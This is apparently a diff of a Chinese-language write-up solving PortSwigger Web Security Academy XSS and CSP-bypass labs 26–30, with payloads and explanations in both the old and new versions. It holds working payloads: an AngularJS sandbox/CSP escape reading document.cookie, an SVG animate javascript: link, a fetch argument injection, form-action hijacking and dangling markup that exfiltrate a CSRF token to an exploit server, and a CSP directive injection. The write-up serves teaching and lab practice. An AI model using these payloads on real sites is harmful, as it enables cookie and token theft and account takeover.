-- 把下面的跳转脚本放进 exploit server 的 Body，Store 后 Deliver，域名替换为当前靶场：
+- 双重限制：CSP（`script-src 'self'` 一类，禁止内联 `<script>` 与 `on*` 原生事件属性，但允许同源脚本）+ AngularJS 沙箱
+- Angular 检测到 CSP 后进入 CSP 模式，会换一套表达式解析方式、避免使用 `Function` 构造函数，因此第 25 关那套 `charAt` 污染 + `orderBy` 二次编译在这里失效
+- payload（放进 exploit server 的 Body，Store 后 Deliver，域名换成当次实例）：
 
 ```html
 <script>
-location='https://<LAB>.web-security-academy.net/?search=%3Cinput%20id=x%20ng-focus=$event.composedPath()|orderBy:%27(z=alert)(document.cookie)%27%3E#x';
+location='https://<你的靶场ID>.web-security-academy.net/?search=%3Cinput%20id=x%20ng-focus=$event.composedPath()|orderBy:%27(z=alert)(document.cookie)%27%3E#x';
 </script>
 ```
 
-- 解码后的注入点为 `<input id=x ng-focus=$event.composedPath()|orderBy:'(z=alert)(document.cookie)'>#x`
-- **原理**
-  - `ng-focus` 是 Angular 指令属性，表达式由 Angular 内部解析执行，不走内联脚本，因此绕过 CSP
-  - `$event` 是事件指令注入的事件对象；`$event.composedPath()` 返回事件传播路径数组 `[input, ..., body, html, document, window]`，最后一项是 `window`，把 `window` 藏进数组以避开显式引用检查
-  - `|orderBy:'...'` 遍历左侧数组并对每一项求值谓词；遍历到 `window` 时，谓词在 window 作用域下执行
-  - 谓词写成 `(z=alert)(document.cookie)`：先把全局 `alert` 赋给变量 `z`，再通过 `z(...)` 间接调用，避开沙箱对 `window` 直接调用的检查
-  - `#x` 是 URL 锚点，浏览器加载后自动聚焦 `id=x` 的元素触发 `ng-focus`；`#` 必须裸写，编码成 `%23` 会被当成查询参数的一部分，因此借助 exploit server 跳转
+- 逐段拆解：
+  - `ng-focus` 是 Angular 自己的指令属性，不是浏览器原生 `onfocus`，表达式由 Angular 内部解析执行，不走内联脚本 → 绕过 CSP
+  - `$event` 是 Angular 在事件指令中注入的事件对象；`$event.composedPath()`（Chrome 新版，旧版为 `$event.path`）返回事件传播路径数组 `[input, ..., body, html, document, window]`，最后一项是 `window`；作用是把 window 藏进数组，不显式写 `window`
+  - `|orderBy:'...'`：`|` 是 Angular 过滤器语法，`orderBy` 会遍历左边数组、把冒号后的谓词表达式对每一项求值；遍历到 `window` 时谓词就在 window 作用域下执行；这关允许使用字符串，和第 25 关“无字符串”不同
+  - 谓词写 `(z=alert)(document.cookie)` 而非直接 `alert(document.cookie)`：先把全局 `alert` 赋给变量 `z`，再通过 `z(...)` 间接调用，不触发 Angular 沙箱对 `window` 直接调用的检查
+  - `#x` 是 URL 锚点，浏览器加载后自动聚焦 `id=x` 的元素触发 `ng-focus`；`#` 必须裸写不能编码成 `%23`，否则会被当成查询参数的一部分，所以要借 exploit server 跳转过去
 
-## 27. 第二十七关
+## 27. SVG animate 改 href
 
-- 事件属性与超链接被禁，`<svg>` 的 `animate` 标签仍可用
-- `<a>` 标签本身不写 `href`，由 `animate` 在页面加载后动态写入，WAF 放行
+- 事件属性和超链接被禁，`svg` 的 `animate` 标签可用，因此可以用 `animate` 动态修改属性值
 - payload：
 
-```html
-<svg><a><animate attributeName=href values=javascript:alert(1) /><text x=20 y=20>Click me</text></a>
-```
+  ```html
+  <svg><a><animate attributeName=href values=javascript:alert(1) /><text x=20 y=20>Click me</text></a>
+  ```
 
-- `attributeName=href` 动态修改父级 `<a>` 的 `href` 属性，`values` 写入 `javascript:` 伪协议，点击 `Click me` 触发
+  - `attributeName=href` 要动态修改父级 `<a>` 标签的 `href` 属性：a 标签中并没有直接出现 `href` 属性，WAF 放行，而页面加载后由 `animate` 动态设置
+  - 使用 JavaScript 伪协议
+  - 按要求制作 click 图标
 
-## 28. 第二十八关
+## 28. fetch 追加实参
 
-- 输入被拼进 `Back to Blog` 链接的 `javascript:` URL 中，作为 `fetch` 的请求体
-- 源码结构：
-
-```html
-<a href="javascript:fetch('/analytics', {method:'post',body:'/post?postId=4'}).finally(_ => window.location = '/')">Back to Blog</a>
-```
-
-- 初始思路为闭合逃逸，但圆括号、空格、方括号、尖括号、双引号均被拦截
-- 改用参数注入：闭合 `body` 字符串和对象，给 `fetch` 追加实参
-- payload：
-
-```text
-'},x=x=>{throw/**/onerror=alert,1337},toString=x,window+'',{x:'
-```
-
-- 拼接后的调用等价于：
+- 前端把输入拼接进超链接中进行访问记录，并设置返回根目录的跳转动作：`<a href="javascript:fetch('/analytics', {method:'post',body:'/post%3fpostId%3d4'}).finally(_ => window.location = '/')">Back to Blog</a>`
+- 初始思路是闭合逃逸，但特殊字符被拦截（圆括号、空格、方括号、尖括号、双引号）
+- payload：`'},x=x=>{throw/**/onerror=alert,1337},toString=x,window+'',{x:'`
+- 被拼接后即塞入第二个表达式参数，使 `fetch` 函数执行前先计算表达式：
 
 ```js
 fetch('/analytics',
@@ -426,28 +437,33 @@ fetch('/analytics',
 ).finally(...)
 ```
 
-- **原理**
-  - JS 调用函数前从左到右求值所有实参，新增实参在 `fetch` 执行前就会先执行
-  - `x=x=>{throw/**/onerror=alert,1337}` 定义箭头函数 `x`；`/**/` 是内联注释，用来代替空格绕过空格过滤
-  - `throw` 后的逗号表达式先执行 `onerror=alert`，再抛出 `1337`；未捕获异常触发 `onerror` 调用 `alert(1337)`，不用写 `alert()` 的括号，绕开圆括号拦截
-  - `toString=x` 把全局 `toString` 指向 `x`；`window+''` 触发对象转字符串，调用 `window.toString` 即 `x`，等效于 `x()`，同样不需要写括号
-  - 末尾 `{x:'` 与页面原有剩余代码拼回合法语法
+- 无法直接写 `alert()`：可以通过反引号模板调用，也可以通过 `throw` + `onerror` 调用
+- 内联注释绕过空格
+- 定义代码块并命名为 `x`，方便后续调用
+- 将 `window.toString` 属性改为 `x`
+- `window+''` 将 window 对象和空字符串相加，JS 中对象加字符串会进行类型转换，触发 `window.toString`
+- 相当于执行 `x()`，绕过了圆括号拦截，成功调用函数
 
-## 29. 第二十九关
+## 29. 表单注入与外带 token
 
-- 用题目提供的账号登录，编辑邮箱页面的表单以 POST 发往 `/my-account/change-email`，含隐藏字段 `csrf`；目标是获取 bot 的 csrf token 或借 bot 的会话提交
-- 页面 `email` 输入框的 `value` 直接拼接 URL 参数，可用双引号闭合逃逸
-- 初始 DOM 中 `value` 为空：
+- 使用题目所给账号登录，进入更新邮箱页面，查看页面源码，发现表单中有隐藏字段：
+
+```html
+<input required type="hidden" name="csrf" value="C38vv4JI5ejloMmpzTHjJgbRtpJOeQ8G">
+```
+
+- 即输入中带有 csrf token，且使用 POST 方法发往 `/my-account/change-email`，因此目标是取得 bot 的 csrf token
+- 观察实时 DOM 渲染，发现 `label` 标签下的 `name="email"` 标签是没有自动完成属性的元素，也就是存在隐藏参数值没有被完整补全：
 
 ![email 输入框初始 DOM](03-level29-email-input.png)
 
-- 传入 `?email=1@qq.com` 后，输入值被拼进 `value` 属性并回显在 DOM 中：
+- 此时 `value` 是空的；尝试在 URL 参数中添加 `email=任意邮箱值`，发现在输入框中出现注入的语句，右侧 DOM 中也显示出输入语句被直接拼接至 `value` 中，因此只需要引号闭合逃逸：
 
 ![email 参数拼进 value](04-level29-email-reflect.png)
 
-- CSP 没有限制 `form-action` 与 `navigate-to`，表单的提交目标不受限
-- 方法一：闭合后注入提交按钮，`formaction` 覆盖表单 `action` 指向 exploit server，`formmethod="get"` 覆盖原 POST，使 `email` 与 `csrf` 一起进入查询串发往攻击服务器
-- 放入 exploit server 的脚本：
+- CSP 中没有限制 `form-action` 与 `navigate-to`，因此表单的提交路径是不受限的
+- 逃逸出来后添加 `button` 标签：通过 `formaction="https://exploit-.../exploit"` 覆盖表单原本的 `action`，将提交目标改为攻击服务器；`formmethod="get"` 覆盖表单原本的 POST 改成 GET；bot 点击此按钮就会把所有带有 `name` 的字段（`email` 和 `csrf`）发送至攻击服务器
+- 脚本如下，解码后为 `/my-account?email=foo@bar"><button formaction="https://exploit-.../exploit" formmethod="get">Click me</button>`：
 
 ```html
 <script>
@@ -455,14 +471,10 @@ location = 'https://0ae000530457c7c381db94940093008e.web-security-academy.net/my
 </script>
 ```
 
-- 解码后为 `/my-account?email=foo@bar"><button formaction="https://exploit-.../exploit" formmethod="get">Click me</button>`
-- bot 点击后，exploit server 的访问日志得到 `csrf`：`eBbqPmD2Z9gBHVeJ0uUx5tQvmBHt1oOY`
-- **原理**
-  - `formaction` 与 `formmethod` 是提交按钮的覆盖属性，按钮必须位于 `<form>` 内部才会生效；它们临时覆盖所在表单的 `action` 和 `method`
-  - 只改 `formaction` 不改 `formmethod` 时，token 仍在 POST 请求体里；exploit server 的访问日志只记录请求行，不记录请求体，日志里只有 `POST /exploit`，看不到 token
-  - 两个属性一起写，GET 请求行才会带出 `email` 与 `csrf`
-- 方法二：拿到 token 也无法登录 bot，因为缺少 bot 的 session；改为直接注入提交按钮，沿用原表单的 `action`、`method` 与隐藏字段 `csrf`，借 bot 的浏览器提交
-- 脚本：
+- 发送后在记录中的 GOT 后可以得到 token 值 `eBbqPmD2Z9gBHVeJ0uUx5tQvmBHt1oOY`
+- 后来发现获取 token 并没有什么用：修改邮箱还需要 bot 的 session，而我们无法通过页面信息外带 session，也就是有更改所需的 token 值，但无法登录 bot 的账号
+- bot 的设置是看到 click 就会点，因此如果只是为了达到更改 bot 邮箱的目的，根本不需要窃取 token，而是直接用 bot 的浏览器（存储着 session 和 csrf token 的客户端）发起请求即可
+- 脚本如下，解码后为 `/my-account?email=hacker@evil-user.net"><button type="submit">Click me</button>`：
 
 ```html
 <script>
@@ -470,21 +482,27 @@ location = 'https://0ae000530457c7c381db94940093008e.web-security-academy.net/my
 </script>
 ```
 
-- 解码后为 `/my-account?email=hacker@evil-user.net"><button type="submit">Click me</button>`
-- bot 点击按钮后以自身会话和页面隐藏的 `csrf` 提交，邮箱改为 `hacker@evil-user.net`
-- 也尝试过悬空标记：常规悬空标记被 CSP 拦截；改用 `<base target='` 可把含 `csrf` 的后续 HTML 吞进 `window.name`，再由攻击服务器读取，但流程更长，最终采用提交按钮方案
+- 此外，题目所给的悬空标记被 CSP 策略拦截：悬空标记的本意是开一个不闭合引号的属性，浏览器会往后找直至下一个引号，把中间所有 HTML 都当作属性值吞进去，直到遇见引号，将 csrf token 包含在其中，就能将其外带
+- 使用 `base target` 为页面所有链接设置 `window.name`（标签页窗口自带的字符串属性，可读可写，能够跨域读取信息），因此使用悬空标记 `target='` 将 csrf token 包括进 `window.name` 中
+- 让浏览器在跳转到攻击服务器时将窗口名设置为带有 token 的部分，窗口加载攻击服务器页面
+- 随后让攻击服务器读取当前窗口名 `window.name` 作为参数访问本机，便能在日志中得到 token
+- 脚本如下：`if` 走两次分支，窗口名为空则去包含 token，点 Click me 后跳转回攻击服务器进行二次判定，此时窗口名不为空，读取并发送：
 
-## 30. 第三十关
-
-- 响应头 CSP 直接把可控的 `token` 值拼进去，可注入新指令覆盖原规则
-- payload：
-
-```text
-https://<LAB>.web-security-academy.net/?search=%3Cscript%3Ealert%281%29%3C%2Fscript%3E&token=;script-src-elem%20%27unsafe-inline%27
+```html
+<script>
+if (window.name) {
+  new Image().src = '/exploit?DATA=' + encodeURIComponent(window.name);
+} else {
+  location = 'https://0ae000530457c7c381db94940093008e.web-security-academy.net/my-account?email="><a href="https://exploit-0a1d0098041fc75a813193a3011c00e8.exploit-server.net/exploit">Click me</a><base target=\'';
+}
+</script>
 ```
 
-- **原理**
-  - `script-src` 控制页面所有脚本来源，包括 `<script>` 标签与事件处理器
-  - `script-src-elem` 是 Chrome 75+ 引入的细粒度指令，只控制 `<script>` 标签，优先级高于 `script-src`
-  - `'unsafe-inline'` 允许内联脚本；注入 `;script-src-elem 'unsafe-inline'` 覆盖原规则对 `<script>` 元素的限制
-  - 页面本身的 `<script>alert(1)</script>` 因此得以执行
+## 30. CSP 注入 script-src-elem
+
+- 后端返回的响应头中，直接将可控的 `token` 值拼接进了 CSP，因此可以通过 CSP 注入覆盖原规则，对内联脚本放行，实现 XSS 攻击
+- `script-src`：控制页面所有脚本来源（包括 `<script>` 标签和事件处理器）
+- `script-src-elem`：Chrome 75+ 引入的更细粒度指令，专门控制 `<script>` 标签；浏览器规定 `script-src-elem` 的优先级高于 `script-src`，会覆盖后者对 `<script>` 元素的限制
+- `'unsafe-inline'`：允许执行内联脚本
+- payload：`https://YOUR-LAB-ID.web-security-academy.net/?search=%3Cscript%3Ealert%281%29%3C%2Fscript%3E&token=;script-src-elem%20%27unsafe-inline%27`
+- 即两个动作：`token` 注入改变 CSP 策略，直接进行最基础的 XSS 攻击
